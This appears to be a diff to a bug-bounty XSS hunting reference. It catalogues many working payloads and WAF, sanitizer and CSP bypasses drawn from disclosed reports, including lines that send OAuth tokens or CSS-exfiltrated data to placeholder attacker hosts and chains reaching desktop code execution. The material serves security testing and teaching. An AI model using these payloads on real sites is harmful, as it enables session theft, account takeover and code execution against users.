+- **Trix / text editors paste-plaintext sink** — ctrl-shift-v "paste plaintext" in Nextcloud Text markdown editor writes into DOM innerHTML before schema filtering → HTML injection from plaintext paste.
+- **PM reply-quote render path bypass** — sanitized message embedded RAW inside a `<textarea>` when quoted in Reply → `</textarea><script>...` fires in admin reply editor. Quote/reply render paths skip sanitization.
+- **jQuery `escapeSelector` surrogate-pair bug** — `charCodeAt` escapes one code unit, incomplete escape → selector injection `'div[id="\uD83D\uDC4D;alert(1)//"]'`. Test jQuery version + selector construction from user data.
+- **Markdown image-src scheme gap** — `![alt](javascript:eval(atob('...')))` — renderer blocks `javascript:` in links but not image src. Test image src and other attr-specific allowlists separately.
+- **SVG XML-entity whitelist disable** — `<!DOCTYPE svg [<!ENTITY elem "">]><svg onload=alert(1)>` — declaring an XML entity disables the element/attribute whitelist entirely, so onload passes. Also `<!--?php "--><script>confirm(20)</script>?&gt;` PHP-style tag variant.
+- **SVG SMIL mutation** — `<a xlink:href="?"><circle r="400"></circle><animate attributeName="xlink:href" begin="0" from="javascript:alert(document.domain)" to="&" /></a>` — href starts safe, `<animate>` rewrites it to `javascript:` at render.
+- **Control-char scheme bypass in markdown** — `<a href="\x01java\x03script:confirm(document.domain)">` — interleaved ASCII 0x01/0x03 hide `javascript:` from the scheme allowlist but browsers strip control chars on navigation.
+
+### WAF / parser differentials (fourth-pass)
+
+- **Optional-chaining Akamai bypass** — `'"><A HRef=\" AutoFocus OnFocus=top/**/?.['ale'%2B'rt'](document%2Bcookie)>` — backslash-quote in attr + optional-chaining `top/**/?.[` + `'ale'+'rt'` concat dodges keyword filters. Variant: `document+cookie` (no dot) dodges `document.cookie` literal filters.
+- **Safari-only event handlers F5 ASM misses** — `<audio onwebkitplaybacktargetavailabilitychanged="...">` + destructuring-obfuscated eval `{var{3:s,2:h,5:a,0:v,4:n,1:e}='earltv'}[self][0][v+a+e+s](e+s+v+h+n)(origin)`.
+- **`onbeforescriptexecute` catalog** — Firefox-only handler on unknown tags: `<test/onbeforescriptexecute=confirm`h1poc`>` and `<brute onbeforescriptexecute='confirm(document.domain)'>`; 11 WAF-missed events: `onsearch`, `onwebkitanimationiteration`, `ondataavailable`, `onreceived`, `onpopstate`, `ontransitionend`, `onwebkitplaybacktargetavailabilitychanged`, etc.
+- **Double-encoded quote in URL path** — `%2522` double-encoded quote in the PATH (not query) bypasses the WAF to break `href="..."` of `<link rel="canonical">`: `.../paymentmethod/hkjhk%2522onclick=%2522confirm(...)%2522id=%2522checkoutButton`. Use `==` prefix to dodge `decodeURIComponent`, `confirm(/-/g` paren-bypass, `this.ownerDocument.domain` instead of `document`; chain `id="checkoutButton" onclick=` so an existing `$("#checkout").trigger('click')` gadget fires it.
+- **Regex tag-strip bypass via double open bracket** — `<<a/:<"a">img src=# onerror=confirm('XSSED')>` — regex consumes `<a/:<"a">` (greedy to first `>`), leftover `<`+`img...` reassembles into a live `<img>`.
+- **Request-URI parser differential** — `//x:1/:///%01javascript:alert(document.cookie)/` — invalid port `x:1` blocks the 302 in Firefox, the fallback "you should be redirected" link renders `\x01javascript:` as a live href.
+- **Control-char in markdown href** — covered above.
+- **Unquoted-attribute space injection** — when `<>="` are ALL filtered: `?q=a+readonly` renders "readonly" as an HTML attribute disabling the search input — no quotes needed. Test space-separated attrs in unquoted reflections.
+- **VCS-config / metadata-as-HTML sinks** — GitLab `.gitmodules` `url = javascript:alert('XSS');` → clicking the submodule dir in Files renders the JS url as a link → stored XSS; WP theme-editor `/* Template Name: <script>confirm(document.cookie);</script> */` file-header comment parsed unescaped into the admin editor list. Version-control and template-metadata fields are user-parsed content.
+- **Markup-renderer mXSS (GitLab Banzai)** — HTML4(Nokogiri)-vs-HTML5 parser diff: `<svg><style><img/src="0"onerror="alert(0)"></style></svg>` (HTML4 rejects `/` tag/attr separator, browser accepts); plus `link_pattern` gsub double-replacement into href/alt, Gollum `[[a|url]]` unsanitized-href source, and `<input title>` gl-show-field-errors render path.
+- **Format-string / template-placeholder scheme injection (Weblate)** — Editor Link `%(branch)s:alert(1);//https://` — name a branch `javascript` so the placeholder substitution produces the `javascript:` scheme; stored `javascript:confirm(document.domain)` fires on Source-String click; case-mixed `javaScript:` variant for self-XSS.
+- **postMessage + own-property escaping bypass** — receiver checks `hasOwnProperty` before escaping the message payload; attacker sends a structured-clone-able `new File([""],"<img src=xx: onerror=alert(document.domain)>")` whose read-only `.name` is NOT an own property → unescaped into innerHTML. When only own-properties are trusted, pass exotic objects (File, Blob) instead of plain strings.
+- **Rails `t()` translation-key XSS** — `_html`-suffixed missing-key I18n error is `html_safe` and echoes the key; unescaped `:default` param (CVE-2020-15169, patched in Action View only). `?q=__test_<script>...` → key reflected as safe HTML.
+- **Browser-CSP-support detection** — stored XSS that fires ONLY in IE11 because the app's CSP header is unsupported there (`CSP blocked in modern browsers` → re-test IE11/legacy before dismissing a finding).
+- **Rocket.Chat `chat.postMessage` attachments render gate** — `attachments[0][fields][0][value]` renders HTML only when `image_url` is also set, and `<` must be the leading char — a new render path vs MessageTypes.
+
+### WAF / filter bypasses (fifth-pass)
+
+- **Hex-escape server-vs-browser decode gap** — server escapes `<>` but `\x3cscript\x3e` passes and the browser JS lexer decodes it → `<script>` in DOM (undetected by XSS Auditor). Always try `\xNN` hex escapes inside JS-string/HTML context even when `<>` look filtered.
+- **Call-expression XOR + backtick dodge** — `OnFocus=;1^(print)\`\`^1` invokes `print` via backtick template XORed with `1` so keyword regexes miss; pair `AutoFocus` for zero-interaction fire. General rule: `(fn)\`\``, `1^(fn)\`\`^1`, `0||fn` etc. to hide function names.
+- **Uppercase + hex-escape allowlist bypass** — `javascript:` check passes `javascripT:paypal.com`; use `PAYPAL.com` (uppercase global exists) then `PAYPAL.com=1,location='javascript:\x3csvg\x20onload=alert\x28document.domain\x29\x3e'` — `\x28` hex escapes dodge blocked parens/semicolons.
+- **Substring-removal filter reassembly** — filter strips `http` → `htthttpps` reassembles to `https`. Same family as quote-removal reassembly; probe single-keyword strip filters by doubling the keyword.
+- **Whitespace-inside-scheme bypass** — `javascript\n:alert('xss')` — a contiguous `javascript:` check misses it (whitespace between name and colon), browsers strip whitespace on navigation. Also `%19Jav%09asc%09ript%3a`, form-feed `<%0crameset%20src=''>` (defeats greedy `<(.*)>` strip, HTML5 whitespace).
+- **Trailing `http://` substring trick** — `javascript:alert(document.domain+"http://")` appends `http://` as a JS string to pass a contains-`http` check.
+- **Entity-encoded bracket reconstruction** — `"/>&_lt;_script>alert(1)&_lt;/scr_ipt&gt` — entity-encoded angle brackets reconstruct `<script>` at render (stored field).
+- **Backslash-before-quote filter** — filter appends `\` before `"` but not `'` → use single-quoted attrs `<iframe src='//google.com'></iframe>`.
+- **Server-level 400 error page XSS** — malformed `Transfer-Encoding: chunked` + `Content-Length` makes the Apache error page echo the raw request body verbatim after the standard HTML error; `<script>` at end of response. Test parser-induced error pages, not just app 404s.
+- **Path-concat open redirect accepts `javascript:`** — `https://host/web/sign-inhttps://host/javascript:alert(1)/` passes a URL-prefix/leading-host check; 302 `Location: javascript:` + fallback `<a href>` renders it → XSS. Test `javascript:` on redirects that only prefix-check.
+
+### CSS-injection sinks (fifth-pass)
+
+- **CSS-escape string-token breakout** — sanitized inline style `content:"\0026quot;; background:url(//attacker)"` — `\0026` decodes to `&` closing the string → inject arbitrary CSS → IP/UA exfil. Audit CSS-escape sequences inside sanitized style values.
+- **Unquoted `url()` paren-breakout** — `background="data:image/png,x);background:url(//attacker/track)"` — `)` closes `url()`, injects CSS properties past the CSS URL callback even with `allow_remote=false`.
+- **CSS sanitizer exact-match bypass** — `position: fixed !important` defeats `strcasecmp($value,'fixed')===0` exact match → full-viewport phishing overlay. Test `!important`/trailing tokens against value-allowlist sanitizers.
+
+### DOM sinks / postMessage (fifth-pass)
+
+- **`window.opener` postMessage check bypass** — handler validates `e.source===window.opener` (NOT origin) — attacker opens target in a popup, becomes the opener, check passes. Audit postMessage handlers checking `source` identity instead of `origin`.
+- **Shopify Embedded SDK `Shopify.API.setWindowLocation`** — `window.location = data` accepts `javascript:` with no scheme check. Delivery chain: cookie-stuffing via RFC-6265 longer-path cookie priority (`_master_udr=EVIL;path=/admin/oauth` beats domain-scoped cookie) + login-CSRF + last-store redirect.
+- **Trust-any-tenant-shop postMessage** — handler trusts ANY tenant shop origin → malicious shop iframes shared privileged checkout origin, posts `action:createMapAndMarkers` with `title:"<img src=xx: onerror=alert(document.domain)>"` → map-marker label rendered as HTML.
+- **Hash-param remote-script sink** — `tv-chart.html#indicatorsFile=//attacker/tv-chart-poc` → `$.getScript(urlParams.indicatorsFile)`. Grep for `$.getScript(urlParams.x)` / `$el.getScript(hash)` fed by fragment params.
+- **Chained query→fragment sink** — reflected `?q=` writes `document.body.innerHTML=location.hash`, so the real payload rides in `#<img src=x onerror=prompt(1)>` dodging query-side filters.
+- **Extension hash→navigation sink** — `chrome-extension://.../page.html#file:///etc/passwd` + `a[rel=noopener][download] href=location.hash.slice(1)` → arbitrary local/file download + omnibox URL-spoofing (`javascript:` blocked by extension CSP but `file://` not).
+- **jQuery `$.ajax` auto-eval of attacker JS** — `$.ajax()` auto-evals any `application/javascript` response; attacker endpoint via unvalidated field → XSS past CSP when `connect-src` still allows attacker domain. Audit `$.ajax`/`$.getScript` whose URL comes from user data.
+
+### Import / upload / parse sinks (fifth-pass)
+
+- **Spreadsheet-cell sink** — `<script>alert(\`xss!\`)</script>` in an XLSX cell renders unescaped into an HTML `<td>` when the app displays parsed workbook data (exceljs). Test file-parse previews (XLSX, CSV, PDF, DOCX) as render sinks.
+- **MathML upload MIME gap** — Rails Active Storage `.mml` → `application/mathml+xml` not treated as executable → served inline; `<math xmlns=... href="javascript:alert(location)">` fires in Firefox (HTML5sec #130). Probe rare MIME types on upload services.
+- **HTML file-export / GDPR "Download My Data" path** — export writes message+username raw into generated `.html` (no escapeHTML, no CSP meta); attacker poisons every channel member's export, fires in `file://` context.
+- **Filename→authenticated request gadget** — import page renders filename via `innerHTML`; name a file `<button formaction=/api/email_addresses formmethod=post name=email value=attacker@example.com>Take over.zip</button>` — victim click submits with real session+CSRF token → email-change ATO. File names become interactive HTML.
+- **Flash SharedObject poisoning** — `moogaloop.swf?cdn_url=` loads attacker SWF into f.vimeocdn.com SecurityDomain, writes `com.conviva.livePass.lastSwfUrls`, so every site embedding the player loads attacker flash persistently (cache-dependent).
+- **WP custom-post-type privilege gap** — `register_post_type` with `capabilities: edit_posts` lets a **contributor** write arbitrary `post_meta` that a shortcode echoes unsanitized → stored XSS → admin privesc. Audit custom post types for capability==contributor + meta reflection.
+- **Broken-theme folder-name reflection** — WP broken-theme detail page reflects the theme **folder name** unescaped; rename theme dir to `<img src=x onerror=alert(1)>` → stored XSS in wp-admin.
+- **Server-side template JS-string interpolation** — bracket-template `[[ const n='${name}' ]]` interpolates user input into a JS string; server escapes `<>` but hex escapes pass.
+- **Error-dialog XSS that's actually STORED** — attacker GETs `/alerts/delete/id/1234<img+src+onerror=...>`, error with the unsanitized ID persists server-side; victim just visits `/alerts/` → fires (no attacker link needed). Verify whether "reflected" errors persist.
+
+### Detection / classification nuances (fifth-pass)
+
+- **Don't dismiss `text/plain` reflections** — IE<10 MIME-sniffs `Content-Type: text/plain` responses as HTML and executes (cure53 IE<10 bypass). Check response Content-Type before calling a reflection unexploitable.
+- **Universal XSS via first-party asset + postMessage** — AV URL-Advisor balloon served as FIRST-PARTY content on every domain (`www.google.com/../ua/url_advisor_balloon.html`) + postMessage without origin check + clickjacking = inject JS into any origin. Grep for first-party-origin pages reachable via path traversal.
+- **MITM body-field relocation** — Fiddler moves XSS from safe-rendered field to raw-rendered field while keeping body byte-length identical so the client's content-hash integrity check passes → stored XSS. Integrity-checked request bodies still vulnerable to field-relocation.
+
+### Scheme-validation / sanitizer blind spots (sixth-pass)
+
+- **`esc_url()` bypass via legacy `%uXXXX`** — `<a href="javascript%u003Aalert(/XSS/)">` — WP `_convert_urlencoded_to_entities` converts `%u003A` to `&#58;` AFTER `esc_url()` sanitization, so the `javascript:` scheme survives. Test legacy Microsoft `%u` encoding on URL-sanitized hrefs.
+- **Scheme-colon hex-escape lazy activation** — WP `shortcode_parse_atts()` `stripcslashes()` turns `\x3a`→`:` — comment `<a href="javascript\x3aalert(1);">` passes `esc_url()` at submit, becomes live `javascript:` only after admin edits+saves. Test hex-escaped colons that sanitize-at-write but activate-at-re-save.
+- **`wp_targeted_link_rel()` attribute-position regex injection** — `<a title=" target='abc' rel= onmouseover=alert(/XSS/) ">` — the rel regex ignores attribute position, re-serializes with a `"` delimiter injected inside the quoted title, breaking out to add `onmouseover` (BuddyPress). Audit attribute-regex "normalizers" that re-emit markup.
+- **CSS-escape in the function NAME, not just string** — `background:u\72l(http://foo.com)` (hex-escaped `r` in `url`) evades image-proxy URL replacement. CSS-escape the keyword itself (`\72l`, `\65 xpression`).
+- **Rails `link_to` fed from params** — `<%= link_to 'Back', params[:back] %>` + `?back=javascript%3Aalert(boom)%3B` = `javascript:` href. Grep `link_to`/`redirect_to`/`url_for` taking raw params.
+- **Rails `j()`/`escape_javascript` template-literal gap** — does NOT escape backticks or `${}`: `<script>let a = \`<%= j '`+alert`' %>\`</script>` and `${alert()}` placeholder eval. Test template-literal contexts, not just classic string contexts.
+- **AutoLinker regex no-protocol-allowlist** — code-block autolinker `/\w+:\/\/[...]/g` → `[code]javascript://%0dalert(document.cookie)[/code]` becomes a live `javascript:` link in stored comments (SyntaxHighlighter). Audit autolink regexes for protocol filtering.
+- **Autolink-idempotency (double URL→link conversion)** — Gemfile `gem '<img/src/onerror=alert(location)>', '2'` — the SECOND autolink nests the live tag inside the first auto `<a href>`. Test markdown rendered twice.
+- **AutoLinker+Markdown combo space-attr breakout** — auto `<a href="...">` attribute gets space-injected attrs via `https:// style=... target=_blank data-x=` with eval gadget `Array.prototype[Symbol.hasInstance]=eval,'alert\x28\x27XSS\x27\x29;'instanceof[]` + `onanimationiteration`.
+- **Sanitizer anchored to first line only** — payload placed after a leading `\r\n` (`\r\n<script>alert(1);</script>`) is never sanitized. Test multi-line inputs against sanitizers.
+
+### WAF / filter bypasses (sixth-pass)
+
+- **High-hex-byte WAF filter bypass** — insert `%80`–`%FF` (beyond `%7f`) between `%2522` and `%2520` — `...%2522%FF%2520accesskey='x'%2520onclick='confirm\`1\`'` survives while `%7F` gets filtered. Fuzz `%80`-`%FF` between double-encoded tokens.
+- **Double-encoded space in self-referential param** — `unsafe_link=https://twitter.com/safety/unsafe_link_warning?unsafe_link=...%2520onmouseover=alert(1)%2520style=font-size:100pt%2520` (IE-only). Nested self-referential params with `%2520` spaces.
+- **Complementary-param gating** — payload only reflects/fires when SIBLING params are also populated/changed (`xtl_amount_type=</script><svg/onload=...>` needs `xtl_coupon_code`+`xtl_amount`). Don't dismiss a non-firing payload — populate the whole param set.
+- **Function-call argument injection** — `?auth_code=,%20alert(123));//&auth_type=phone\` — comma+close-paren break into a generated JS call. Test injection into generated function-call args.
+- **Backslash-reassembly (sacrificial backslashes)** — stored `'<\i\m\g \s\r\c=x \o\n\e\r\r\o\r=\a\l\e\r\t('XSS')\>'` — server strips backslashes on render, tag reassembles. Test `\` between every tag char.
+- **Unclosed void-element with absorbed quote** — when `>` filtered: `'"><img src=x onerror=alert(1) x=y` — trailing `x=y` absorbs the app's appended quote/`>`; img still parses. Test unclosed tags letting the app close them.
+
+### postMessage / SDK gadget banks (sixth-pass)
+
+- **MarketTo prefix-check bypass (cross-TLD)** — check `i.indexOf(event.origin)===0` where `i=https://app-sj17.marketo.com/`; register shorter prefix domain `app-sj17.ma` (different TLD, same subdomain label) → event.origin is a strict string-prefix of trusted origin. Register sibling-TLD with same label to pass prefix checks.
+- **Shopify Embedded SDK gadget bank** — postMessage messages with no origin check: `{"message":"Shopify.API.remoteRedirect","data":{"location":"javascript:..."}}`; `Shopify.API.Modal.initialize` with `data.src="javascript:..."`; `Shopify.API.setWindowLocation` accepts `javascript:`. Grep SDK handler names for `message`-dispatched methods.
+- **reveal.js postMessage RPC → innerHTML** — `{"method":"addKeyBinding","args":[{"keyCode":666,"description":"<img src=x onerror=alert(document.domain)>"}]}` then `toggleHelp` → `showHelp` innerHTML. Test presentation/framework postMessage RPC for HTML-rendering args.
+
+### Desktop / client-app sinks (sixth-pass)
+
+- **`html="true"` framework attr (Panorama/Steam)** — game-client UI framework Panorama `<Label html="true">` parses input as raw HTML — grep layout files for `html="true"`; `<a onmouseover='javascript:SteamOverlayAPI.OpenExternalBrowserURL("file://C:/.../calc.exe")'>` via SourceMod `KickClient()` (no char limit) → RCE.
+- **Desktop client renders server error body as HTML in privileged dialog** — `<A HREF="file:///C:/WINDOWS/system32/calc.exe">` executes local files with no prompt (Nextcloud Windows client). Test client dialogs that echo HTTP error bodies.
+- **Desktop file:// iframe arbitrary file read** — admin Home Body `<iframe src="file://c:/.../hosts" onload="alert(iframe.contentDocument.body.innerHTML)">` (Rocket.Chat Desktop); also `<script>` stripped but event handlers kept → `<img src=0 onerror=alert(0)/>`. Test admin-rendered HTML for file:// iframes.
+- **Web-torrent client `.torrent` filename XSS** — unsanitized filename → XSS on `localhost:<port>` UI; iframe-able + port-brute-forceable, JS persisted via service worker for later runs on that port.
+
+### Stored-render / delivery nuances (sixth-pass)
+
+- **Branch-name stored XSS in notification email** — create branch `<script>alert(1)</script>` via git client (UI blocks it, git doesn't), open MR from fork, assign victim-repo member as reviewer → email renders branch name unsanitized (GitLab). Test git-client-created names bypassing UI validation.
+- **Cookie NAME (not value) reflection** — cookie name `zzz<script>alert(document.domain)</script>=zzz;path=/;domain=.mil` reflected → XSS on Registration.aspx. Deliver via sibling-subdomain XSS setting the named cookie.
+- **Cookie-reflection + cookie-reader endpoint chain** — Referer-less `/cookies?name=X&value=Y` setter/reader (gnar.grammarly.com) — stuff `gnar_containerId="</noscript><script src=//evil/poc.js></script><noscript>"` (reflected raw in noscript-only img tag while normal img src IS encoded) → XSS reads HttpOnly cookies by GETting the same /cookies echo endpoint same-origin. Look for cookie set/echo endpoints.
+- **Scraped-content reflection (URL-analysis tools)** — SEO grader fetches attacker's site and echoes each `<img>` `src` attribute unescaped — plant `src="111<img src=1 onerror=alert(123)>"` on your own page → reflected XSS on grader's origin. Attacker-controlled site → XSS in scanners/grader tools.
+- **Email-ingestion sink** — attacker emails team address with Subject `"><img src=x onerror=alert(document.cookie);>` — inbox email viewer renders subject line as HTML (stored XSS via email delivery). Test email-to-web ingest (ticketing, inboxes, parse endpoints).
+- **Dynamic SVG template injection** — `svg/core/logo/logo?color=f00"/><g onload=...>` breaks out of a server-side SVG template attr; CSP kills JS but missing `form-action` leaves `<foreignObject><div xmlns=...><form action="//evil.test">` phishing login form. Test SVG template param breakouts + `form-action` absence.
+- **OAuth token-harvest stored XSS chain** — payload loads FB SDK then `FB.login(function(){$.post('//attacker',FB.getAuthResponse())})` to steal accessToken+signedRequest; chain login-CSRF (`asyncLogin` form) + logout-CSRF so victim lands in attacker context and clicks Edit.
+- **Watch-expression constant override (IDE/debugger)** — override hardcoded `get_datetime()` in sandbox code to return `'<img src=x'+'one'+'rror=alert(1)>'` → watch response renders unsanitized; fires on any collaborator who re-validates or clones+runs. Test IDE/notebook sandboxes with shared execution.
+- **`readonly`/input UI-disable via attr injection** — covered above (unquoted-attribute space injection).
+- **`target=_blank` opener abuse on stored config link** — stored `javascript:` in admin-config URL + `target="_blank"` → `window.opener.$('meta[name=csrf-token]')` CSRF-token theft to add SSH key (Grafana). Test opener access on stored config links.
+
+### Sandbox / template-engine escapes (seventh-pass)
+
+- **JS-eval sandbox escape (notevil)** — `Object.getOwnPropertyDescriptors(fn.__proto__).constructor` → `.bind(x,'return this...')` → `pop()` reaches Function ctor/global `this` → RCE in node, XSS via `react-schema-form` `condition` field. Audit notevil/sandboxed-eval libs with `Function`/constructor reachability.
+- **WYSIWYG editor code-view→normal-view re-parse sink (Froala)** — inject `<iframe srcdoc="<img src=x onerror=alert(document.domain)>">` in code view, executes on switching back to rich view. Also WP post-editor mXSS `<HTML xmlns: ><audio><audio src=wp onerror=alert(0X1)>` fires only on HTML-tab→Visual-tab switch.
+- **Reference-redaction double-encode flaw** — `<a href=... title="title">xss &lt;img onerror=alert(1) src=x></a>` — `data-original` stores HTML-encoded content, redactor decodes on re-render → HTML injection; CSP bypass via `data-remote`/`data-type=script` + full-screen `<img height=10000 width=10000>`.
+- **CSTI via sandboxed `__proto__` URL parsing (prototype pollution → XSS)** — Wistia E-v1.js: `?__proto__.innerHTML=<iframe srcdoc=...>` — `i.url.parse(location.href)` pollutes Object, `elem.fromObject` gadget copies polluted keys onto elements → arbitrary HTML. Swiftype st.js deparam-in-hash: `#__proto__[asd]=alert(1)` → `$.each(config.install.hooks, ... eval(hookFunction))` gadget. Grep embed scripts for URL-parse into object keys + an `eval`/`fromObject` consumer.
+- **`\uXXXX`-escape bypass of HTML-encoding in DOM flow** — reflected param is HTML-encoded in source, but `\u0022\u003e\u003cimg src=x onerror=alert(1)\u003e\u003cx y=\u0022` decodes when read into a JS var and appended via element creation.
+
+### Electron / desktop RCE chains (seventh-pass)
+
+- **Electron RCE from XSS** — overwrite `RegExp.prototype.test` to make `electron.shell.openExternal` accept `file:///` URL, then `target.dispatchEvent(new Event('click'))` on crafted `<a href=file://...>`. Test Electron `shell.openExternal`/`openPath` argument validation.
+- **Referer-gated download smuggling** — server returns `.torrent` headers only when `Referer` present, else serves a `.bat` → bypasses Brave/WebTorrent validation → RCE/XSS on localhost. Test client-side file-type sniffing with Referer-conditional responses.
+- **Legacy active-content upload** — Java Applet `.class`/`.jar` served as `image/jpeg` → browser runs applet from trusted origin with no warning → XSS/active content. Also `.test` extension passing `.html` reject → no Content-Type → MIME-sniff XSS; AppCache manifest upload → victim-browser-persistent XSS.
+- **Rails ActiveStorage blob ProxyController `?disposition=inline`** — honored regardless of file type → serve uploaded SVG/HTML inline; no CSP header for blob/SVG responses. Rewrite `redirect`→`proxy` in blob URL.
+
+### Media / player sinks (seventh-pass)
+
+- **WebVTT subtitle/caption file upload** — Flash player renders cue text as HTML unsanitized → XSS on caption activation. Subtitle/media-track files are a distinct render sink.
+- **VAST/VMAP ad-spec metadata as carrier** — attacker-hosted VMAP `<tw:cta_open_url url="javascript:alert(1)"/>` → `$("<a target='_blank'>").attr('href', ctaLink)`; same player has `$.get(e)` no-datatype remote-JS and `player_url` → iframe `javascript:` sinks.
+- **JWPlayer embed reconfiguration via query params** — `params[vars][logo][link]=data:text/html;base64,...` interpreted as player `setup()` vars → clickable logo executes JS in about:blank + `logo.file` overlay redirect. Test player `setup()` param injection.
+- **Stored username → Flash widget same-origin SWF load** — `<img src="//attacker/xss.swf">` in a Name field loads external SWF inside the Flash player's same-origin security context (not a flashvar sink).
+- **Sanitizer-tooltip SVG external load** — `<svg><use xlink:href=".../xss.svg#xss"/></svg>` in issue title; svg contains `<foreignObject><iframe srcdoc='<script src=...>'></iframe>` → XSS on hover (Firefox); host JS via CI job artifacts to flip MIME text/plain→application/javascript past nosniff.
+- **Google Tag Manager container ID as script sink** — `redditmedia.com/gtm/jail?id=GTM-<attacker-id>` loads attacker's GTM tag on trusted origin; escalate to cookie-bomb DoS via `document.cookie='xN='+Array(3900).join(0)+';Path=/;Domain=.redditmedia.com'`.
+
+### Config / CI / infra sinks (seventh-pass)
+
+- **GitLab CI stored XSS** — job/dependency NAMES (e.g. `test<iframe srcdoc='<script src=...></script>'></iframe>`) land in build `failure_message` marked `.html_safe`; `<iframe srcdoc>` fires despite CSP. Also `kubernetes.namespace: <img src=x onerror=alert(1)>` in `.gitlab-ci.yml` → `%{kubernetesNamespace}` in environments UI. Test CI/CD error strings as sinks.
+- **Cloud-Save settings API = persistent localStorage XSS** — `POST /settings.js` → `kp`/`kae`; 30-char limit bypassed with `"><svg/onload=eval(\`'+URL)>` reading full payload from the URL fragment (`#';alert(document.domain);`).
+- **User-controlled GTM container** — covered above.
+- **Package-registry HTML listing** — PyPI `requires_python='"><script>alert(1)</script>'` reflected in `/packages/pypi/simple/<pkg>` `<a data-requires-python>` (50-char limit only).
+- **OpenAPI JSON in repo blob viewer** — SwaggerUIBundle renders `description` HTML (class/style overlay + data-remote data-type=script UJS CSP bypass via jQuery.globalEval).
+- **`parseToolOutput` of config files** — always test CI/CD YAML, package manifests, and openapi specs for HTML sinks.
+
+### postMessage / third-party libs (seventh-pass)
+
+- **postMessage → React component state** — `{ast:{code:"<img src='x' onError={() => alert(document.location)} />"}}` feeds a React component that renders JSX from message state (Shopify Polaris demo). Test postMessage-fed component props.
+- **Third-party ad lib `document.write` of page URL** — `?term=#asdf'-alert(document.domain)-'asdf` quote-breaks out of the JS single-quote string where the hosting page URL is embedded. Hunt ad/dynamic-content scripts that embed `location.href`.
+- **URL param in server-generated share-button JS string** — page URL embedded raw in `onclick="window.open('...sharer.php?u=<URL>',...)"` → `?x=');alert(1)//` closes the window.open call (Facebook/LinkedIn share buttons).
+- **Native WebView postMessage → `evaluateJavaScript` UXSS** — Brave iOS U2F handler invokes `U2F.postMessage` directly (no origin check) and embeds unescaped `version` param in `evaluateJavaScript` → cross-origin subframe executes JS on the TOP frame origin.
+- **AngularJS `ng-csp` mode in `srcdoc` iframe** — CSP allows `*.cloudflare.com` script-src → load `angular.js` from whitelist into `srcdoc` iframe with `<body ng-app ng-csp><img ng-on-error=$event.srcElement.ownerDocument...>` — ng-csp executes inline handlers; `{{7*7}}` confirms.
+
+### Encoding / length-limit bypasses (seventh-pass)
+
+- **Unicode-escape length-limit bypass** — `</script><script src=/ñ.xyz>` — `ñ` renders as `\u00f1`, so `/\u00f1` parses as `//u00f1` comment in Chrome/Safari, firing past a 32-char name limit.
+- **`window.name` carrier past length limits** — stored username `<svg onload=eval(name)></svg>`; attacker iframe sets `window.name` to full JS → eval fires.
+- **Octal escapes in `<style>` values** — CSS `url(cid://\00003c...)` — `\00003c\000027` decode to `<`/`'` inside a style value, escaping the DOM/shadowroot to inject `<form>`; pair with Stimulus `data-controller` to auto-submit a CSRF form with NO `<script>` (CSP-irrelevant).
+- **WAF permissive with param NAMES not values** — inject `'+document.write\`${unescape\`%3cimg src=x onerror=alert(...)\`}\`+'` into an input NAME reflected into a generated-demo JS string (Cloudflare bypass). Test payloads in param names.
+- **`</script><script src=/ñ.xyz>`** — covered above.
+
+### Detection / delivery nuances (seventh-pass)
+
+- **Outbound marketing email greets user by name unescaped** — register username `"><img src=c onerror=alert(1)>` → HTML injection in "Hi <name>" email body. Transactional email render paths are sinks.
+- **Lead-form → email-notification HTML injection** — `<img src=x onload=alert(document.cookie)>` in form fields leaks xsrf-token from email source.
+- **Email-template merge-field/custom-variable insert** — stored value renders raw when the variable is dropped into a campaign email → `" onmouseover="confirm(document.domain)" a="`.
+- **Multipart field NAME as sink** — `name="properties[Artwork file<img onmouseover=alert(2)>]"` in cart add; no CSRF → cross-user. Also POST query-string param-NAME reflection (`/login/process?e22ec"><script>alert(1)</script>edff4caab65=1`) and hidden-input NAME reflection (CVE-2017-18024 AvantFax).
+- **WYSIWYG source button stores raw** — rich-text "Source" button stores raw `<script src>` in DB (bypasses WYSIWYG sanitizer), fires for visitors + admin screens.
+- **Upload rejection error reflects filename** — `"You are not allowed to upload '<img src="c" onerror=alert(1)>'"` (vs covered size-error variant). Also error-path filename on rename attempts.
+- **`<base href=//attacker>` in chat message → notification email** — rewrites all links in the email to attacker path (second-order HTML injection).
+- **Header-reflection: Host and custom headers** — `Who-Platform: test1<script>alert(1)</script>` echoed in 400 `<title>`+`<h1>`; `X-Forwarded-Host: foo"><script src=//attacker/2.js></script><x=".com`. Add Host + custom headers to the UA/Referer header-reflection probes.
+- **`Referer`-derived script load** — page `document.write`s a script path built from `document.referrer`; iframe the target so `document.referrer` = your origin → your `/marketo/common.js` loads (remote-script sink via referrer not param).
 
 ---
 
@@ -802,3 +1177,315 @@ This gate prevents false positives, hallucinated impact, and non-reproducible fi
 - **`hunt-http-smuggling`** — Smuggling delivers an XSS payload into the response queue of the NEXT victim's request, even on endpoints that sanitize their own inputs. Chain primitive: smuggle a request whose response (carrying attacker HTML) is served as the body of the next legitimate user's GET / → reflected XSS at every visitor without any URL parameter visible in their address bar.
 - **`security-arsenal`** — Reach for the XSS payload bank (SVG+style, math+style mXSS, CSP-bypass JSONP gadgets, HTML5 event handlers WAFs miss) before hand-crafting payloads; also the always-rejected list to confirm self-XSS / alert-only PoCs are not submittable.
 - **`triage-validation`** — Run the Pre-Severity Gate before claiming Critical on stored XSS that only fires in the attacker's own session, or before claiming reflected XSS where the canary appears HTML-encoded (`&lt;`) in the response body — those are the two most common downgrade-to-N/A traps.
+
+---
+
+## Disclosed Report Citations (First-Pass, 200 reports)
+
+Index of the technique sources referenced above (H1 ID → technique). Citations anchor every first-pass technique to its public disclosure.
+
+- **H1 #1004833** — `document.location.replace(location.search.slice(1))` DOM sink → open redirect / same-context JS.
+- **H1 #1010466** — quote/space-free `String.fromCharCode` payload + `&#x20` spaces in `onerror`, delivered via CSRF, fires in support chat.
+- **H1 #1029668** — client-side `type=email`→`type=text` validation bypass → stored XSS in email field.
+- **H1 #1031613** — CSS injection style-breakout overlays 2FA dialog to phish tokens (UI redressing, no JS).
+- **H1 #1040639** — `\x3c`/`\x3e` hex-escape multi-context polyglot closing textarea+script+comment.
+- **H1 #1054526** — `<noscript>` breakout: `</noscript>` honored inside noscript raw-text → live `<img>`.
+- **H1 #105659** — legacy CSS `expression(alert(1))` injection in style params (IE≤10).
+- **H1 #1072868** — swagger-ui on old DOMPurify; Rails UJS `data-remote="true" data-type="script"` CSP-bypass gadget; `?url=` loads remote openapi.yaml.
